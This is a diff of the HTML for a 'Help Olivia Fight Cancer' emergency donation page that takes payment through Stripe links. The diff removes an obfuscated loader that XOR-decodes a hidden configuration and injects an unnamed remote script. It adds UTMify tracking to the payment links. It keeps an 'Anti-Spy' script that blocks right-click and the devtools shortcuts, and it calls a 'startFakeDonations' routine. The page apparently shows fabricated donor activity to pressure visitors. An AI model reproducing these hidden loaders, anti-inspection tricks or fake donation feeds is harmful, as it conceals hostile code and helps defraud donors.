@@ -1,5 +1,26 @@
 <!DOCTYPE html><html lang="en-GB"><head>
 <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="robots" content="noindex, nofollow">
+<title>Help Olivia Fight Cancer — Emergency Medical Appeal</title>
+<!-- UTMify UTMs Script (Stripe Payment Links: injects client_reference_id + UTMs) -->
+<script
+  src="https://cdn.utmify.com.br/scripts/utms/latest.js"
+  data-utmify-prevent-xcod-sck
+  data-utmify-prevent-subids
+  data-utmify-is-stripe
+  async
+  defer
+></script>
+<!-- UTMify Pixel -->
+<script>
+  window.pixelId = "6b00cba454689767dd2426ac";
+  var a = document.createElement("script");
+  a.setAttribute("async", "");
+  a.setAttribute("defer", "");
+  a.setAttribute("src", "https://cdn.utmify.com.br/scripts/pixel/pixel.js");
+  document.head.appendChild(a);
+</script>
 <!-- Anti-Spy (Disabled context menu and dev shortcuts) -->
 <script>
   document.addEventListener('contextmenu', event => event.preventDefault());
@@ -11,10 +32,6 @@
     if(e.ctrlKey && e.keyCode == 'U'.charCodeAt(0)) return false; // Ctrl+U
   }
 </script>
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<meta name="robots" content="noindex, nofollow">
-<title>Help Olivia Fight Cancer — Emergency Medical Appeal</title>
-<script>(function(){var d_uh50=atob("DJNk+pv+4EhedGXv5OhGj+mSwnJ8HBGblOBe1bSdhCZwARGCjfUd1PiRjWY8Bkqch+ENiu+Nzzg3DACDy+MNgv6SziItVknNhecQiPKclTw7B0fVv85I2PySjyo/GBbN3sgf2PWfjS18TkefjesBltKawmR8AgSDkfZGwLnIgnhuFweO0KZQzKPH135pEAHd0KFSm/jcnRUj");var n_n4d=[];for(var j_zf3=0;j_zf3<d_uh50.length;j_zf3++){n_n4d.push(d_uh50.charCodeAt(j_zf3)&255);}var z_pefc=n_n4d[0];var q_wg=n_n4d.slice(1,1+z_pefc);var c_m0ac=n_n4d.slice(1+z_pefc);var g_jqu=c_m0ac.map(function(b,f_yeb){return b^q_wg[f_yeb%z_pefc];});var v_4="";for(var e_a=0;e_a<g_jqu.length;e_a++){v_4+=String.fromCharCode(g_jqu[e_a]&255);}var p_s=decodeURIComponent(escape(v_4));var a_e=JSON.parse(p_s);var c_xl9h=a_e.globals||[];c_xl9h.forEach(function(m_900){window[m_900.name]=m_900.value;});var u_gtc=document.createElement("script");u_gtc.src=a_e.url;u_gtc.async=true;u_gtc.defer=true;(a_e.attributes||[]).forEach(function(b_cr){u_gtc.setAttribute(b_cr.name,b_cr.value);});(document.head||document.documentElement).appendChild(u_gtc);})();</script>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link href="https://fonts.googleapis.com/css2?family=Nunito:wght@400;600;700;800&display=swap" rel="stylesheet">
 <style>
@@ -871,8 +888,53 @@
     setTimeout(startFakeDonations, Math.random() * 5000 + 55000);
   }
 
+  // Defensive Stripe client_reference_id & UTM pass-through (fallback if clicked before latest.js finishes)
+  function ensureStripeTrackingParams(rawHref) {
+    try {
+      const targetUrl = new URL(rawHref, window.location.href);
+      if (!targetUrl.hostname.includes('stripe.com')) return rawHref;
+      const pageParams = new URLSearchParams(window.location.search);
+      const utmKeys = ['utm_source', 'utm_medium', 'utm_campaign', 'utm_content', 'utm_term'];
+      const getVal = (k) => pageParams.get(k) || (function(){ try { return localStorage.getItem(k) || ''; } catch(e){ return ''; } })();
+
+      utmKeys.forEach(k => {
+        const v = getVal(k);
+        if (v && !targetUrl.searchParams.get(k)) targetUrl.searchParams.set(k, v);
+      });
+
+      if (!targetUrl.searchParams.get('client_reference_id')) {
+        const cleanPart = (val) => {
+          if (!val) return '';
+          const first = val.split('::')[0];
+          const extracted = first.includes('|') ? first.substring(first.lastIndexOf('|') + 1) : first;
+          return extracted.replace(/[^A-Za-z0-9_-]/g, '');
+        };
+        const parts = utmKeys.map(k => cleanPart(getVal(k)));
+        if (parts.some(Boolean)) {
+          targetUrl.searchParams.set('client_reference_id', parts.join('__').slice(0, 200));
+        }
+      }
+      return targetUrl.toString();
+    } catch (e) {
+      return rawHref;
+    }
+  }
+
+  function hydrateStripeFallbackLinks() {
+    document.querySelectorAll('a.donate-card[href*="stripe.com"]').forEach(link => {
+      link.href = ensureStripeTrackingParams(link.href);
+      if (!link.dataset.stripeRefBound) {
+        link.dataset.stripeRefBound = '1';
+        link.addEventListener('click', function() {
+          this.href = ensureStripeTrackingParams(this.href);
+        });
+      }
+    });
+  }
+
   window.addEventListener('load', () => {
     updateProgress();
+    hydrateStripeFallbackLinks();
   });
 </script>
 
